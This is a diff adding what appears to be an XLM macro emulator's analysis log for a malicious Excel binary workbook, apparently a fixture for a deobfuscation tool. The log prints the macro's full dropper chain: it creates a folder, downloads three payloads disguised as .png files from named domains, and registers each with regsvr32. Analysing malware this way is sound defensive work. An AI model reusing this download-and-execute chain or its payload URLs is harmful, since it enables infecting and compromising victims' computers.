@@ -1,0 +1,28 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: LEKJF!E1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: LEKJF!E1
+XLM:E7                                           , FullEvaluation    , FORMULA()
+XLM:E7                                           , FullEvaluation    , FORMULA(e,Fe2!I4)
+XLM:E7                                           , FullEvaluation    , FORMULA()
+XLM:E7                                           , FullEvaluation    , FORMULA(r,Fe1!B4)
+XLM:E7                                           , FullEvaluation    , FORMULA("CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Educ"",0)",E10)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Educ",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://michelletaxservices.com/Q6SBX24ZHSN1/4.png"",""C:\Educ\mw1.ocx"",0,0)",E12)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://michelletaxservices.com/Q6SBX24ZHSN1/4.png","C:\Educ\mw1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Educ\mw1.ocx"")",E14)
+XLM:E7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://nourishinghandscare.com/xtHnTg53T/4.png"",""C:\Educ\mw2.ocx"",0,0)",E16)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://nourishinghandscare.com/xtHnTg53T/4.png","C:\Educ\mw2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Educ\mw2.ocx"")",E18)
+XLM:E7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://tlnetworkingsolutions.com/ti8oaQaCM/4.png"",""C:\Educ\uex.xex"",0,0)",E20)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://tlnetworkingsolutions.com/ti8oaQaCM/4.png","C:\Educ\uex.xex",0,0) -> 0 [PartialEvaluation]
+XLM:E7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Educ\uex.xex"")",E22)
+XLM:E7                                           , FullEvaluation    , FORMULA("RETURN()",E30)
+XLM:E7                                           , FullEvaluation    , true
+XLM:E10                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Educ",0)
+XLM:E12                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://michelletaxservices.com/Q6SBX24ZHSN1/4.png","C:\Educ\mw1.ocx",0,0)
+XLM:E14                                          , HostAction        , EXEC("regsvr32 C:\Educ\mw1.ocx")
+XLM:E16                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://nourishinghandscare.com/xtHnTg53T/4.png","C:\Educ\mw2.ocx",0,0)
+XLM:E18                                          , HostAction        , EXEC("regsvr32 C:\Educ\mw2.ocx")
+XLM:E20                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://tlnetworkingsolutions.com/ti8oaQaCM/4.png","C:\Educ\uex.xex",0,0)
+XLM:E22                                          , HostAction        , EXEC("regsvr32 C:\Educ\uex.xex")
+XLM:E30                                          , FullEvaluation    , RETURN()
